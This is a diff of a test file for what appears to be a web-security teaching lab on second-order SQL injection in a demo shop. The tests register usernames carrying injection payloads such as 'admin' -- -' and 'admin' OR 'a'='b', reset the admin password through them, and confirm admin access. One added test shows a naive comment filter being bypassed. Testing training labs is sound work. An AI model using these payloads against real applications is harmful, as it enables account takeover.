@@ -1,15 +1,13 @@
 import { after, beforeEach, test } from "node:test";
 import assert from "node:assert/strict";
-import { ORIGINS, cookiePair, demoFences, getPage, postForm, readTrace, shopSql } from "./helpers.ts";
+import { ORIGINS, cookiePair, demoFences, getPage, postForm, readTrace, restoreShopUsers, shopSql } from "./helpers.ts";
 
 const base = (mode: string) => `${ORIGINS.shop}/v/sqli-second-order/${mode}`;
 const HOSTILE = "admin' -- -";
 const NEW_PASSWORD = "taken-over-2026";
 
-const RESTORE =
-  "DELETE FROM users WHERE username NOT IN ('admin','erik.lund','anna.berg','sofia.nyman','lars.holm','maja.ek','nils.strand','ida.sund'); UPDATE users SET password_hash = MD5('nordvik-admin-demo-only') WHERE username = 'admin'";
-beforeEach(() => shopSql(RESTORE));
-after(() => shopSql(RESTORE));
+beforeEach(restoreShopUsers);
+after(restoreShopUsers);
 
 const register = (mode: string, customer: string) => postForm(`${base(mode)}/register`, { customer, address: "mallory@example.com", secret: "x" });
 const changePassword = (mode: string, cookie: string, secret: string) => postForm(`${base(mode)}/account/password`, { secret }, cookie);
@@ -120,10 +118,11 @@ test("fixed: changing the password ends the user's other sessions and renews thi
 test("the lesson's Demo is the Victim pane only, and its Vulnerable part walks to the back office", async () => {
   const lesson = "A03/sql-injection/second-order.md";
   assert.deepEqual(await demoFences(lesson), [], "no attacker-terminal step");
-  assert.deepEqual(await demoFences(lesson, "victim-link"), ["account/password", "login", "account/password"]);
+  assert.deepEqual(await demoFences(lesson, "victim-link"), ["account/password", "login", "account/password", "login"]);
   const victim = await demoFences(lesson, "victim");
   assert.deepEqual(victim.slice(0, 6), [HOSTILE, "mallory@example.org", "x", NEW_PASSWORD, "admin", NEW_PASSWORD]);
-  assert.deepEqual(victim.slice(6), ["admin' OR 'a'='b", "mallory@example.org", "x", "admin' -- -4", "mallory@example.org", "x", "taken-over-fixed"]);
+  // Naive: the plain name refused, then the comment-free name, its password change and the admin's sign-in.
+  assert.deepEqual(victim.slice(6), ["admin' -- -3", "mallory@example.org", "x", "admin' OR 'a'='b", "x", "taken-over-naive", "admin", "taken-over-naive"]);
   // The walk as HTTP: sign up, open Change password, set the password, open the sign-in page, sign in as admin.
   const reg = await postForm(`${base("vulnerable")}/register`, { customer: HOSTILE, address: "mallory@example.org", secret: "x" });
   assert.equal(reg.status, 303, reg.text);
@@ -134,4 +133,18 @@ test("the lesson's Demo is the Victim pane only, and its Vulnerable part walks t
   const admin = await signIn("vulnerable", "admin", NEW_PASSWORD);
   assert.equal(admin.location, "admin");
   assert.match((await getPage(`${base("vulnerable")}/admin`, cookiePair(admin))).text, /Welcome back, admin/);
+});
+
+test("naive, as the lesson walks it: the refused name, then the bypass on the refused page's kept address, lands in the back office", async () => {
+  const refused = await postForm(`${base("naive")}/register`, { customer: "admin' -- -3", address: "mallory@example.org", secret: "x" });
+  assert.equal(refused.status, 200);
+  assert.match(refused.text, /Usernames can(&#39;|')t contain --, # or \/\*\./);
+  assert.match(refused.text, /name="address" value="mallory@example\.org"/, "the refused page keeps the address the next step relies on");
+  assert.equal(refused.setCookies.length, 0);
+  const reg = await postForm(`${base("naive")}/register`, { customer: "admin' OR 'a'='b", address: "mallory@example.org", secret: "x" });
+  assert.equal(reg.status, 303, reg.text);
+  assert.equal((await changePassword("naive", cookiePair(reg), "taken-over-naive")).status, 303);
+  const admin = await signIn("naive", "admin", "taken-over-naive");
+  assert.equal(admin.location, "admin");
+  assert.match((await getPage(`${base("naive")}/admin`, cookiePair(admin))).text, /Welcome back, admin/);
 });
